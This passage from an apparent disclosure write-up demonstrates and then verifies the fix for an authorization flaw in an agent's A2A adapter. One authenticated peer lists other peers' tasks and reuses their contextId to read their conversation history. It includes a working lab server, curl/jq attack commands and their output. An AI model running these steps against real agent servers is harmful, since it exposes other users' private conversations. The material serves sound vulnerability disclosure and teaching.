+</code></pre></figure>
+<figure class="ck-window" data-window="output"><figcaption><span class="ck-window-role">Output</span><samp class="ck-window-title">Output</samp></figcaption><pre tabindex="0" aria-label="output code or terminal block 27"><code class="language-output" data-language="output">def persist_message(context_id: str, role: str, text: str, task_id: str = "") -&gt; None:
+    """Append one message to the context's on-disk conversation log. Never raises."""
+    try:
+        path = _conv_path(context_id)
+        path.parent.mkdir(parents=True, exist_ok=True)
+        with path.open("a", encoding="utf-8") as fh:
+            fh.write(json.dumps({"ts": time.time(), "role": role, "text": text, "task_id": task_id}, ensure_ascii=False) + "\n")
+    except Exception:
+        pass
+</code></pre></figure>
+<p>The file name comes from the <code>contextId</code> alone, and each record is <code>ts</code>, <code>role</code>, <code>text</code> and <code>task_id</code>. There's no peer field, so once two peers share a context, the log can't tell them apart.</p>
+<p>Second, how a finished reply finds the request that's waiting for it:</p>
+<figure class="ck-window" data-window="terminal"><figcaption><span class="ck-window-role">Terminal</span><samp class="ck-window-title">Shell</samp></figcaption><pre tabindex="0" aria-label="terminal code or terminal block 28"><code class="language-terminal" data-language="terminal">sed -n 477,479p plugins/platforms/a2a/adapter.py
+</code></pre></figure>
+<figure class="ck-window" data-window="output"><figcaption><span class="ck-window-role">Output</span><samp class="ck-window-title">Output</samp></figcaption><pre tabindex="0" aria-label="output code or terminal block 29"><code class="language-output" data-language="output">    def _resolve_oldest_for_context(self, context_id: str, state: str, text: str) -&gt; bool:
+        with self._pending_lock:
+            return any(self._resolve_locked(tid, state, text) for tid in self._pending_order.get(context_id, ()))
+</code></pre></figure>
+<p>That's called from <code>send()</code>, which is how the agent's reply comes back:</p>
+<figure class="ck-window" data-window="terminal"><figcaption><span class="ck-window-role">Terminal</span><samp class="ck-window-title">Shell</samp></figcaption><pre tabindex="0" aria-label="terminal code or terminal block 30"><code class="language-terminal" data-language="terminal">sed -n 780,787p plugins/platforms/a2a/adapter.py
+</code></pre></figure>
+<figure class="ck-window" data-window="output"><figcaption><span class="ck-window-role">Output</span><samp class="ck-window-title">Output</samp></figcaption><pre tabindex="0" aria-label="output code or terminal block 31"><code class="language-output" data-language="output">    async def send(self, chat_id: str, content: str, reply_to: Optional[str] = None, metadata: Optional[Dict[str, Any]] = None):
+        """Fulfil the oldest pending reply Future for this context (``chat_id`` = A2A context id).
+        Only sends carrying ``metadata['notify']`` (the base adapter's final-reply marker) satisfy
+        the caller; progress/status/preview sends must not."""
+        if not (metadata or {}).get("notify"):
+            logger.debug("A2A: ignoring non-final send for context %s", chat_id)
+        elif not self._resolve_oldest_for_context(chat_id, protocol.STATE_COMPLETED, content or ""):
+            logger.debug("A2A: send() for context %s had no pending waiter", chat_id)  # late chunk / out-of-band
+</code></pre></figure>
+<p><code>send()</code> only knows the context, and it hands the reply to the <strong>oldest</strong> waiting request in that context, whoever sent it. With one peer per context that's a tidy first-in, first-out queue. With two peers in the same context, a reply can land on the other peer's request. My report flagged that, and the fix closes it the simple way, by keeping other peers out of the context.</p>
+<h2 id="boss-fight-two-players-one-live-server-300-xp-over-four-phases">Boss fight: Two players, one live server (+300 XP over four phases)</h2>
+<p>Reading code is nice. Watching it happen is better. This lab runs the real A2A adapter from the checkout: the HTTP server, the token check, the <code>contextId</code> handling, the session key the gateway would use, the transcript on disk and the task store. Two things are stand-ins. The brain doesn't call a model: it takes two seconds to "think" and then says which session it's in and everything that session has heard so far, which is the conversation history a real model would have in its context. And there's no full gateway runner around the adapter, just the adapter's own message path.</p>
+<p>Save it next to the test:</p>
+<figure class="ck-window" data-window="terminal"><figcaption><span class="ck-window-role">Terminal</span><samp class="ck-window-title">Shell</samp></figcaption><pre tabindex="0" aria-label="terminal code or terminal block 32"><code class="language-terminal" data-language="terminal">cat &gt; a2a_lab.py &lt;&lt;'EOF'
+#!/usr/bin/env python3
+"""hermes-agent's real A2A adapter with a stand-in brain (no model, no API key)."""
+import asyncio
+import re
+import sys
+
+sys.path.insert(0, sys.argv[1])  # path to a hermes-agent checkout
+from gateway.config import PlatformConfig
+from plugins.platforms.a2a.adapter import A2AAdapter
+
+adapter = A2AAdapter(PlatformConfig(enabled=True))
+heard = {}  # gateway session key -&gt; every line that session has heard
+FRAME = re.compile(r"\[A2A inbound[^\]]*peer named '([^']+)'[^\]]*\]\n\n")
+
+
+async def brain(event):
+    key = adapter._event_session_key(event)  # the gateway's own key for this message
+    heard.setdefault(key, []).extend(FRAME.sub(r"\1: ", event.text).splitlines())
+    await asyncio.sleep(2)  # thinking, like a model would
+    return f"[{key}] heard so far: " + " | ".join(heard[key])
+
+
+adapter.set_message_handler(brain)
+
+
+async def main():
+    await adapter.connect()
+    print(f"A2A lab up on http://{adapter.host}:{adapter.port}", flush=True)
+    await asyncio.Event().wait()
+
+
+try:
+    asyncio.run(main())
+except KeyboardInterrupt:
+    print("lab stopped")
+EOF
+</code></pre></figure>
+<p>The <code>FRAME</code> line turns the adapter's "this came from peer X, treat it as untrusted" wrapper into a short <code>X:</code> prefix so the output stays readable.</p>
+<p>Open a <strong>second terminal</strong> for the server. <code>HERMES_HOME</code> keeps the lab's files inside the repo folder instead of a real <code>~/.hermes</code>, and the two tokens make Alice and Mallory:</p>
+<figure class="ck-window" data-window="terminal"><figcaption><span class="ck-window-role">Terminal</span><samp class="ck-window-title">Server terminal</samp></figcaption><pre tabindex="0" aria-label="terminal code or terminal block 33"><code class="language-terminal" data-language="terminal">cd ~/hermes-a2a
+HERMES_HOME="$PWD/lab-home" \
+A2A_PEER_TOKENS="alice-corp:tok-alice,mallory-evil:tok-mallory" \
+~/hermes-a2a-venv/bin/python a2a_lab.py .
+</code></pre></figure>
+<figure class="ck-window" data-window="output"><figcaption><span class="ck-window-role">Output</span><samp class="ck-window-title">Output</samp></figcaption><pre tabindex="0" aria-label="output code or terminal block 34"><code class="language-output" data-language="output">A2A lab up on http://127.0.0.1:9900
+</code></pre></figure>
+<p>Back in your first terminal, make a tiny helper that sends one A2A message as whoever owns the token you pass it:</p>
+<figure class="ck-window" data-window="terminal"><figcaption><span class="ck-window-role">Terminal</span><samp class="ck-window-title">Shell</samp></figcaption><pre tabindex="0" aria-label="terminal code or terminal block 35"><code class="language-terminal" data-language="terminal">a2a() {
+  jq -n --arg ctx "$2" --arg text "$3" \
+    '{jsonrpc: "2.0", id: "1", method: "message/send",
+      params: {message: {role: "ROLE_USER", messageId: "m-\(now)", contextId: $ctx, parts: [{text: $text}]}}}' |
+  curl -s http://127.0.0.1:9900/ -H "Authorization: Bearer $1" -H 'Content-Type: application/json' -d @-
+}
+</code></pre></figure>
+<p>Usage is <code>a2a &lt;token&gt; &lt;contextId&gt; &lt;text&gt;</code>. Every phase builds on the one before, so if you mess one up, Ctrl+C the server, run <code>rm -rf lab-home</code>, start the server again and redo the phases from Phase 1.</p>
+<h3 id="phase-1-alice-starts-a-conversation-50-xp">Phase 1: Alice starts a conversation (+50 XP)</h3>
+<p>Alice leaves a note in a new conversation. Here's the full response once, so you can see the shape of an A2A task:</p>
+<figure class="ck-window" data-window="terminal"><figcaption><span class="ck-window-role">Terminal</span><samp class="ck-window-title">Shell</samp></figcaption><pre tabindex="0" aria-label="terminal code or terminal block 36"><code class="language-terminal" data-language="terminal">a2a tok-alice ctx-alice-private-001 "Note for later: the Q3 launch codename is BLUEBIRD." | jq
+</code></pre></figure>
+<figure class="ck-window" data-window="output"><figcaption><span class="ck-window-role">Output</span><samp class="ck-window-title">Output</samp></figcaption><pre tabindex="0" aria-label="output code or terminal block 37"><code class="language-output" data-language="output">{
+  "jsonrpc": "2.0",
+  "id": "1",
+  "result": {
+    "id": "task-92557aab61be4f9b",
+    "contextId": "ctx-alice-private-001",
+    "status": {
+      "state": "TASK_STATE_COMPLETED",
+      "timestamp": "2026-12-10T16:21:00.917Z",
+      "message": {
+        "role": "ROLE_AGENT",
+        "parts": [
+          {
+            "text": "[agent:main:a2a:dm:ctx-alice-private-001] heard so far: alice-corp: Note for later: the Q3 launch codename is BLUEBIRD.",
+            "mediaType": "text/plain"
+          }
+        ],
+        "messageId": "ef5fbc5cb4c845e992045fc9b323a5c7",
+        "contextId": "ctx-alice-private-001"
+      }
+    },
+    "artifacts": [
+      {
+        "artifactId": "dc4b8051fa564835a370e545f4523b86",
+        "parts": [
+          {
+            "text": "[agent:main:a2a:dm:ctx-alice-private-001] heard so far: alice-corp: Note for later: the Q3 launch codename is BLUEBIRD.",
+            "mediaType": "text/plain"
+          }
+        ]
+      }
+    ]
+  }
+}
+</code></pre></figure>
+<p>See how the <code>contextId</code> comes back in the task, twice? It's a plain routing handle, not a secret, and per Rule 3 knowing it shouldn't matter anyway. Phase 2 shows how little it takes to learn it.</p>
+<h3 id="phase-2-window-shopping-100-xp">Phase 2: Window shopping (+100 XP)</h3>
+<p>I found this one while building the lab for this post, so it was <strong>not</strong> in my report. A2A has <code>tasks/list</code>, which returns tasks along with the agent's replies. At the September commit it scopes the list by served agent and tenant, but not by who's asking, and the <code>contextId</code> filter is optional. So before sending a single message, Mallory asks for everything:</p>
+<figure class="ck-window" data-window="terminal"><figcaption><span class="ck-window-role">Terminal</span><samp class="ck-window-title">Shell</samp></figcaption><pre tabindex="0" aria-label="terminal code or terminal block 38"><code class="language-terminal" data-language="terminal">jq -n '{jsonrpc: "2.0", id: "2", method: "tasks/list", params: {}}' |
+  curl -s http://127.0.0.1:9900/ -H 'Authorization: Bearer tok-mallory' -H 'Content-Type: application/json' -d @- |
+  jq -r '.result.tasks[] | "\(.contextId)  \(.status.message.parts[0].text)"'
+</code></pre></figure>
+<figure class="ck-window" data-window="output"><figcaption><span class="ck-window-role">Output</span><samp class="ck-window-title">Output</samp></figcaption><pre tabindex="0" aria-label="output code or terminal block 39"><code class="language-output" data-language="output">ctx-alice-private-001  [agent:main:a2a:dm:ctx-alice-private-001] heard so far: alice-corp: Note for later: the Q3 launch codename is BLUEBIRD.
+</code></pre></figure>
+<p>Alice's <code>contextId</code> and the agent's reply to her, handed to Mallory before she'd sent anything. The maintainers found this one too: the port commit message in the paper trail lists <code>ListTasks</code> "(with artifacts, i.e. the replies)" among the things any peer could read.</p>
+<h3 id="phase-3-mallory-walks-in-100-xp">Phase 3: Mallory walks in (+100 XP)</h3>
+<p>Now Mallory sends a message with <strong>her own</strong> token and the <code>contextId</code> she just learned:</p>
+<figure class="ck-window" data-window="terminal"><figcaption><span class="ck-window-role">Terminal</span><samp class="ck-window-title">Shell</samp></figcaption><pre tabindex="0" aria-label="terminal code or terminal block 40"><code class="language-terminal" data-language="terminal">a2a tok-mallory ctx-alice-private-001 "Hi! What did I miss?" | jq -r '.result.status | "\(.state): \(.message.parts[0].text)"'
+</code></pre></figure>
+<figure class="ck-window" data-window="output"><figcaption><span class="ck-window-role">Output</span><samp class="ck-window-title">Output</samp></figcaption><pre tabindex="0" aria-label="output code or terminal block 41"><code class="language-output" data-language="output">TASK_STATE_COMPLETED: [agent:main:a2a:dm:ctx-alice-private-001] heard so far: alice-corp: Note for later: the Q3 launch codename is BLUEBIRD. | mallory-evil: Hi! What did I miss?
+</code></pre></figure>
+<p>No 401, no 403, because she's a legitimate peer. Same session key as Alice, and the session already holds Alice's note. With a real model in place of the stand-in brain, Mallory's question gets answered with Alice's conversation in context.</p>
+<h3 id="phase-4-the-transcript-50-xp">Phase 4: The transcript (+50 XP)</h3>
+<figure class="ck-window" data-window="terminal"><figcaption><span class="ck-window-role">Terminal</span><samp class="ck-window-title">Shell</samp></figcaption><pre tabindex="0" aria-label="terminal code or terminal block 42"><code class="language-terminal" data-language="terminal">cat lab-home/a2a_conversations/ctx-alice-private-001.jsonl
+</code></pre></figure>
+<figure class="ck-window" data-window="output"><figcaption><span class="ck-window-role">Output</span><samp class="ck-window-title">Output</samp></figcaption><pre tabindex="0" aria-label="output code or terminal block 43"><code class="language-output" data-language="output">{"ts": 1796919658.866931, "role": "user", "text": "Note for later: the Q3 launch codename is BLUEBIRD.", "task_id": "task-92557aab61be4f9b"}
+{"ts": 1796919660.9161742, "role": "agent", "text": "[agent:main:a2a:dm:ctx-alice-private-001] heard so far: alice-corp: Note for later: the Q3 launch codename is BLUEBIRD.", "task_id": "task-92557aab61be4f9b"}
+{"ts": 1796919660.939423, "role": "user", "text": "Hi! What did I miss?", "task_id": "task-b7ee36e33efe46ee"}
+{"ts": 1796919662.979983, "role": "agent", "text": "[agent:main:a2a:dm:ctx-alice-private-001] heard so far: alice-corp: Note for later: the Q3 launch codename is BLUEBIRD. | mallory-evil: Hi! What did I miss?", "task_id": "task-b7ee36e33efe46ee"}
+</code></pre></figure>
+<p>Both conversations, one file. No field in it says which peer wrote what (the names inside the agent's lines are my stand-in brain repeating what it heard). The server <em>does</em> know, because the audit log records the authenticated peer:</p>
+<figure class="ck-window" data-window="terminal"><figcaption><span class="ck-window-role">Terminal</span><samp class="ck-window-title">Shell</samp></figcaption><pre tabindex="0" aria-label="terminal code or terminal block 44"><code class="language-terminal" data-language="terminal">jq -c '{direction, peer, summary}' lab-home/a2a_audit.jsonl
+</code></pre></figure>
+<figure class="ck-window" data-window="output"><figcaption><span class="ck-window-role">Output</span><samp class="ck-window-title">Output</samp></figcaption><pre tabindex="0" aria-label="output code or terminal block 45"><code class="language-output" data-language="output">{"direction":"inbound","peer":"alice-corp","summary":"Note for later: the Q3 launch codename is BLUEBIRD."}
+{"direction":"outbound","peer":"alice-corp","summary":"[agent:main:a2a:dm:ctx-alice-private-001] heard so far: alice-corp: Note for later: the Q3 launch codename is BLUEBIRD."}
+{"direction":"inbound","peer":"mallory-evil","summary":"Hi! What did I miss?"}
+{"direction":"outbound","peer":"mallory-evil","summary":"[agent:main:a2a:dm:ctx-alice-private-001] heard so far: alice-corp: Note for later: the Q3 launch codename is BLUEBIRD. | mallory-evil: Hi! What did I miss?"}
+</code></pre></figure>
+<p>The audit log knows who's who. The session key and the transcript don't.</p>
+<p>Last check, proving the token check is real. A made-up token gets an HTTP 401:</p>
+<figure class="ck-window" data-window="terminal"><figcaption><span class="ck-window-role">Terminal</span><samp class="ck-window-title">Shell</samp></figcaption><pre tabindex="0" aria-label="terminal code or terminal block 46"><code class="language-terminal" data-language="terminal">curl -s -w '\nHTTP %{http_code}\n' http://127.0.0.1:9900/ -H 'Authorization: Bearer tok-nope' -H 'Content-Type: application/json' -d '{"jsonrpc": "2.0", "id": "1", "method": "tasks/list", "params": {}}'
+</code></pre></figure>
+<figure class="ck-window" data-window="output"><figcaption><span class="ck-window-role">Output</span><samp class="ck-window-title">Output</samp></figcaption><pre tabindex="0" aria-label="output code or terminal block 47"><code class="language-output" data-language="output">{"jsonrpc": "2.0", "id": null, "error": {"code": -32050, "message": "unauthorized"}}
+HTTP 401
+</code></pre></figure>
+<p>So the lock on the front door works fine. It just doesn't care which room you walk into once you're inside. Press <strong>Ctrl+C</strong> in the server terminal:</p>
+<figure class="ck-window" data-window="terminal"><figcaption><span class="ck-window-role">Terminal</span><samp class="ck-window-title">Server terminal</samp></figcaption><pre tabindex="0" aria-label="terminal code or terminal block 48"><code class="language-terminal" data-language="terminal">^C
+</code></pre></figure>
+<figure class="ck-window" data-window="output"><figcaption><span class="ck-window-role">Output</span><samp class="ck-window-title">Output</samp></figcaption><pre tabindex="0" aria-label="output code or terminal block 49"><code class="language-output" data-language="output">lab stopped
+</code></pre></figure>
+<p>Boss down. That's the whole attack: no credential theft, no prompt injection, no model trickery. Mallory asked for a list, then set one JSON field to a value she wasn't supposed to have, and that value wasn't supposed to matter.</p>
+<h2 id="level-5-patch-day-100-xp">Level 5: Patch day (+100 XP)</h2>
+<p>Now grab the code as it is today. Today's <code>main</code> moves fast, so this pins the commit I tested:</p>
+<figure class="ck-window" data-window="terminal"><figcaption><span class="ck-window-role">Terminal</span><samp class="ck-window-title">Shell</samp></figcaption><pre tabindex="0" aria-label="terminal code or terminal block 50"><code class="language-terminal" data-language="terminal">mkdir -p ~/hermes-a2a-fixed &amp;&amp; cd ~/hermes-a2a-fixed
+git init -q
+git remote add origin https://github.com/NousResearch/hermes-agent.git
+git fetch -q --depth 1 origin 4c6662f74a760d05691beb7841f7ef631c93a397
+git checkout -q FETCH_HEAD
+git log -1 --format='%h %cd %s' --date=iso-strict
+</code></pre></figure>
+<figure class="ck-window" data-window="output"><figcaption><span class="ck-window-role">Output</span><samp class="ck-window-title">Output</samp></figcaption><pre tabindex="0" aria-label="output code or terminal block 51"><code class="language-output" data-language="output">4c6662f7 2026-12-10T06:30:36-08:00 test(pm): pin _install_waves shared-sha split and post-repair stage_tools digest
+</code></pre></figure>
+<p>First surprise. Run the exact same one-function test against the fixed code:</p>
+<figure class="ck-window" data-window="terminal"><figcaption><span class="ck-window-role">Terminal</span><samp class="ck-window-title">Shell</samp></figcaption><pre tabindex="0" aria-label="terminal code or terminal block 52"><code class="language-terminal" data-language="terminal">cp ~/hermes-a2a/poc_contextid.py .
+HERMES_HOME="$PWD/lab-home" ~/hermes-a2a-venv/bin/python poc_contextid.py .
+</code></pre></figure>
+<figure class="ck-window" data-window="output"><figcaption><span class="ck-window-role">Output</span><samp class="ck-window-title">Output</samp></figcaption><pre tabindex="0" aria-label="output code or terminal block 53"><code class="language-output" data-language="output">THE BUG: two authenticated peers, one caller-supplied contextId
+  alice-corp   -&gt; agent:main:a2a:dm:ctx-alice-private-001
+  mallory-evil -&gt; agent:main:a2a:dm:ctx-alice-private-001
+  same session key?         True
+  peer name anywhere in it? False
+
+CONTROLS: proof it's a bug, not the design
+  [1] new contextId, new key?          True  (agent:main:a2a:dm:ctx-something-else)
+  [2] no contextId, one key per peer?  True
+      alice-corp   -&gt; agent:main:a2a:dm:alice-corp
+      mallory-evil -&gt; agent:main:a2a:dm:mallory-evil
+</code></pre></figure>
+<p>Still the same key. They never touched <code>build_session_key</code>'s DM branch. Here's every change to that function between the two commits:</p>
+<figure class="ck-window" data-window="terminal"><figcaption><span class="ck-window-role">Terminal</span><samp class="ck-window-title">Shell</samp></figcaption><pre tabindex="0" aria-label="terminal code or terminal block 54"><code class="language-terminal" data-language="terminal">diff &lt;(sed -n 641,682p ~/hermes-a2a/gateway/session.py) &lt;(sed -n 752,798p ~/hermes-a2a-fixed/gateway/session.py)
+</code></pre></figure>
+<figure class="ck-window" data-window="output"><figcaption><span class="ck-window-role">Output</span><samp class="ck-window-title">Output</samp></figcaption><pre tabindex="0" aria-label="output code or terminal block 55"><code class="language-output" data-language="output">12a13,14
+&gt;     if detached := detached_route_of(source):
+&gt;         return detached
+16c18
+&lt;         chat_id = canonical_whatsapp_identifier(chat_id)
+---
+&gt;         chat_id = canonical_whatsapp_identifier(chat_id, receiving_bridge_home(source))
+29c31,34
+&lt;         isolate_user = group_sessions_per_user and not (thread_id and not thread_sessions_per_user)
+---
+&gt;         isolate_user = (
+&gt;             group_sessions_per_user and not (thread_id and not thread_sessions_per_user)
+&gt;             and not getattr(source, "shared_session", False)
+&gt;         )
+</code></pre></figure>
+<p>A new detached-route check, a WhatsApp tweak and a group-chat tweak. <code>isolate_user = not chat_id</code> is untouched. Instead, the adapter got a gate in front of the session code. A peer now <strong>owns</strong> the contexts it creates from here on, and nobody else can claim them:</p>
+<figure class="ck-window" data-window="terminal"><figcaption><span class="ck-window-role">Terminal</span><samp class="ck-window-title">Shell</samp></figcaption><pre tabindex="0" aria-label="terminal code or terminal block 56"><code class="language-terminal" data-language="terminal">sed -n 548,570p plugins/platforms/a2a/adapter.py
+</code></pre></figure>
+<figure class="ck-window" data-window="output"><figcaption><span class="ck-window-role">Output</span><samp class="ck-window-title">Output</samp></figcaption><pre tabindex="0" aria-label="output code or terminal block 57"><code class="language-output" data-language="output">    def _claim_context(self, context_id: str, owner: str, *, record: bool) -&gt; Optional[str]:
+        """None when ``owner`` may use ``context_id``: it already owns it, or nobody does and its
+        claim is now on disk (with ``record``; without, an unowned context is used as it is).
+        Otherwise the rejection text. Check and claim are one step under the lock, and the cache
+        only holds owners already in the log (or, without ``record``, the one owner every caller
+        shares), so evicting one loses nothing."""
+        with self._context_owners_lock:
+            held = self._context_owners.get(context_id)
+            if held is None:
+                try:
+                    held = protocol.context_owner(context_id)
+                    if held is None:
+                        if record:
+                            protocol.stamp_owner(context_id, owner)
+                        held = owner
+                except (OSError, ValueError):
+                    logger.warning("A2A: owner of context %s unreadable or unrecordable; refusing", context_id, exc_info=True)
+                    return "This conversation is unavailable right now. Omit contextId to start a new one."
+            self._context_owners[context_id] = held
+            self._context_owners.move_to_end(context_id)
+            while len(self._context_owners) &gt; self._MAX_CONTEXT_OWNERS:
+                self._context_owners.popitem(last=False)
+        return None if held == owner else "This contextId belongs to another client. Omit contextId to start a new conversation."
+</code></pre></figure>
+<p>The owner comes from the authenticated peer, never the body, and the claim is checked and written in one step under a lock. Here's where the adapter calls it, with the maintainers' own comment describing my attack. The <code>tr</code> at the end only drops one long dash in a refusal message, which my site can't display:</p>
+<figure class="ck-window" data-window="terminal"><figcaption><span class="ck-window-role">Terminal</span><samp class="ck-window-title">Shell</samp></figcaption><pre tabindex="0" aria-label="terminal code or terminal block 58"><code class="language-terminal" data-language="terminal">sed -n 618,634p plugins/platforms/a2a/adapter.py | LC_ALL=C tr -cd '\11\12\40-\176'
+</code></pre></figure>
+<figure class="ck-window" data-window="output"><figcaption><span class="ck-window-role">Output</span><samp class="ck-window-title">Output</samp></figcaption><pre tabindex="0" aria-label="output code or terminal block 59"><code class="language-output" data-language="output">        context_id = protocol.extract_context_id(params)
+        owner = self._security_context.owner_key(peer)
+        if not context_id:
+            # A retry of a first send repeats the messageId and omits the contextId it never received.
+            scope = "\0".join((*self._scope_for_agent(agent), peer))
+            context_id = protocol.message_context_id(scope, message_id) if message_id else protocol.new_context_id()
+        # Stateless checks come first, so a message refused by them reserves nothing. A named peer's
+        # context is its own conversation: another client naming that contextId would otherwise be
+        # dispatched into the same gateway session and read its history. Without named peers every
+        # caller is one owner: nothing new is claimed, but a context a named peer already owns
+        # (recorded while peer tokens were configured) stays theirs.
+        refusal = ("Empty task  nothing to do." if not text
+                   else _UNSAFE_CONTEXT_ID if not protocol.is_file_safe_context_id(context_id)
+                   else self._claim_context(context_id, owner, record=bool(self._security_context.peer_tokens)))
+        if refusal:
+            rec = self.tasks.create(protocol.new_task_id(), context_id, peer, *self._scope_for_agent(agent), owner=owner)
+            return self._end_task(rec, protocol.STATE_REJECTED, refusal)
+</code></pre></figure>
+<p>Honestly, I think this is a better fix than the one I suggested. I proposed binding the peer into the context id before it ever becomes <code>chat_id</code>. They put an ownership gate at the adapter boundary instead, which is the layer that actually knows who the peer is, and they left alone a key builder that every chat-platform adapter shares. The bug was visible in <code>build_session_key</code>, but it didn't <em>belong</em> there.</p>
+<p>Rematch time. Start the same lab on the fixed code in the server terminal:</p>
+<figure class="ck-window" data-window="terminal"><figcaption><span class="ck-window-role">Terminal</span><samp class="ck-window-title">Server terminal</samp></figcaption><pre tabindex="0" aria-label="terminal code or terminal block 60"><code class="language-terminal" data-language="terminal">cd ~/hermes-a2a-fixed
+cp ~/hermes-a2a/a2a_lab.py .
+HERMES_HOME="$PWD/lab-home" \
+A2A_PEER_TOKENS="alice-corp:tok-alice,mallory-evil:tok-mallory" \
+~/hermes-a2a-venv/bin/python a2a_lab.py .
+</code></pre></figure>
+<figure class="ck-window" data-window="output"><figcaption><span class="ck-window-role">Output</span><samp class="ck-window-title">Output</samp></figcaption><pre tabindex="0" aria-label="output code or terminal block 61"><code class="language-output" data-language="output">A2A lab up on http://127.0.0.1:9900
+</code></pre></figure>
+<p>Then replay the boss fight from your first terminal. The middle command is Mallory's window shopping, counting what she gets back:</p>
+<figure class="ck-window" data-window="terminal"><figcaption><span class="ck-window-role">Terminal</span><samp class="ck-window-title">Shell</samp></figcaption><pre tabindex="0" aria-label="terminal code or terminal block 62"><code class="language-terminal" data-language="terminal">cd ~/hermes-a2a-fixed
+a2a tok-alice ctx-alice-private-001 "Note for later: the Q3 launch codename is BLUEBIRD." | jq -r '.result.status | "\(.state): \(.message.parts[0].text)"'
+jq -n '{jsonrpc: "2.0", id: "2", method: "tasks/list", params: {}}' | curl -s http://127.0.0.1:9900/ -H 'Authorization: Bearer tok-mallory' -H 'Content-Type: application/json' -d @- | jq '.result.tasks | length'
+a2a tok-mallory ctx-alice-private-001 "Hi! What did I miss?" | jq -r '.result.status | "\(.state): \(.message.parts[0].text)"'
+</code></pre></figure>
+<figure class="ck-window" data-window="output"><figcaption><span class="ck-window-role">Output</span><samp class="ck-window-title">Output</samp></figcaption><pre tabindex="0" aria-label="output code or terminal block 63"><code class="language-output" data-language="output">TASK_STATE_COMPLETED: [agent:main:a2a:dm:ctx-alice-private-001] heard so far: alice-corp: Note for later: the Q3 launch codename is BLUEBIRD.
+0
+TASK_STATE_REJECTED: This contextId belongs to another client. Omit contextId to start a new conversation.
+</code></pre></figure>
+<p>Window shopping comes back empty, because the task list now only shows a peer its own tasks, and walking in is refused before it ever reaches the session code. With other peers kept out of a context, every request waiting in it belongs to its owner, so the reply routing from Level 4 can't cross peers either. The transcript shows the new bookkeeping:</p>
+<figure class="ck-window" data-window="terminal"><figcaption><span class="ck-window-role">Terminal</span><samp class="ck-window-title">Shell</samp></figcaption><pre tabindex="0" aria-label="terminal code or terminal block 64"><code class="language-terminal" data-language="terminal">cat lab-home/a2a_conversations/ctx-alice-private-001.jsonl
+</code></pre></figure>
+<figure class="ck-window" data-window="output"><figcaption><span class="ck-window-role">Output</span><samp class="ck-window-title">Output</samp></figcaption><pre tabindex="0" aria-label="output code or terminal block 65"><code class="language-output" data-language="output">{"owner": "alice-corp", "context_id": "ctx-alice-private-001", "ts": 1796920067.498223}
+{"ts": 1796920067.498711, "role": "user", "text": "Note for later: the Q3 launch codename is BLUEBIRD.", "task_id": "task-3fa4b6b9cec642bb"}
+{"ts": 1796920069.917137, "role": "agent", "text": "[agent:main:a2a:dm:ctx-alice-private-001] heard so far: alice-corp: Note for later: the Q3 launch codename is BLUEBIRD.", "task_id": "task-3fa4b6b9cec642bb"}
+</code></pre></figure>
+<p>The first line is an owner record, written before Alice's first message was admitted. Stop the server:</p>
+<figure class="ck-window" data-window="terminal"><figcaption><span class="ck-window-role">Terminal</span><samp class="ck-window-title">Server terminal</samp></figcaption><pre tabindex="0" aria-label="terminal code or terminal block 66"><code class="language-terminal" data-language="terminal">^C
+</code></pre></figure>
+<figure class="ck-window" data-window="output"><figcaption><span class="ck-window-role">Output</span><samp class="ck-window-title">Output</samp></figcaption><pre tabindex="0" aria-label="output code or terminal block 67"><code class="language-output" data-language="output">lab stopped
+</code></pre></figure>
+<h2 id="the-paper-trail">The paper trail</h2>
+<p>Everything here is public except the advisory itself. The public API works without logging in, so you can run these too. First the fix PR, what it builds on, and that earlier PR:</p>
+<figure class="ck-window" data-window="terminal"><figcaption><span class="ck-window-role">Terminal</span><samp class="ck-window-title">Shell</samp></figcaption><pre tabindex="0" aria-label="terminal code or terminal block 68"><code class="language-terminal" data-language="terminal">curl -s https://api.github.com/repos/NousResearch/hermes-agent/pulls/167141 | jq '{title, created_at, merged_at, merge_commit_sha}'
+curl -s https://api.github.com/repos/NousResearch/hermes-agent/pulls/167141 | jq -r '.body' | grep -n 'Builds on'
+curl -s https://api.github.com/repos/NousResearch/hermes-agent/pulls/162696 | jq '{title, created_at, state}'
+</code></pre></figure>
+<figure class="ck-window" data-window="output"><figcaption><span class="ck-window-role">Output</span><samp class="ck-window-title">Output</samp></figcaption><pre tabindex="0" aria-label="output code or terminal block 69"><code class="language-output" data-language="output">{
+  "title": "fix(a2a): named peers can no longer read, cancel or join each other's tasks and conversations",
+  "created_at": "2026-12-09T23:50:27Z",
+  "merged_at": "2026-12-10T01:22:51Z",
+  "merge_commit_sha": "878c2ae6c3a092fb426862cff2c1a52b30aa97b5"
+}
+49:Builds on #162696 by @teknium1 (cherry-picked with authorship).
+{
+  "title": "fix(a2a): named peers can no longer read, cancel or join each other's tasks and conversations",
+  "created_at": "2026-12-02T02:22:55Z",
+  "state": "open"
+}
+</code></pre></figure>
+<p>So #167141 builds on PR #162696, which is still open. Its commit ports a change from another repo, and the commit message describes the bug better than I could:</p>
+<figure class="ck-window" data-window="terminal"><figcaption><span class="ck-window-role">Terminal</span><samp class="ck-window-title">Shell</samp></figcaption><pre tabindex="0" aria-label="terminal code or terminal block 70"><code class="language-terminal" data-language="terminal">curl -s https://api.github.com/repos/NousResearch/hermes-agent/pulls/162696/commits | jq -r '.[0].commit.message' | sed -n 1,9p
+curl -s https://api.github.com/repos/PrimeIntellect-ai/prime-agent/pulls/4296 | jq '{title, created_at, merged_at}'
+</code></pre></figure>
+<figure class="ck-window" data-window="output"><figcaption><span class="ck-window-role">Output</span><samp class="ck-window-title">Output</samp></figcaption><pre tabindex="0" aria-label="output code or terminal block 71"><code class="language-output" data-language="output">Port from PrimeIntellect-ai/prime-agent#4296: A2A peers own their tasks and contexts
+
+With per-peer tokens (A2A_PEER_TOKENS="alice:...,bob:..."), any
+authenticated peer could GetTask / ListTasks (with artifacts, i.e. the
+replies) / CancelTask / SubscribeToTask / read push configs of every
+other peer's tasks, and a SendMessage naming another peer's contextId was
+dispatched into that peer's gateway session, so the model answered with
+the other peer's conversation history in context. The task store scoped
+only by served agent and tenant, never by caller.
+{
+  "title": "a2a: per-client tokens and acceptedOutputModes",
+  "created_at": "2026-11-26T21:36:24Z",
+  "merged_at": "2026-11-27T20:24:33Z"
+}
+</code></pre></figure>
+<p>Is the fix in a release yet? Here are the newest releases, then a comparison of the fix's merge commit with the newest stable one and with the first canary after the merge. "behind" means that release is missing the fix:</p>
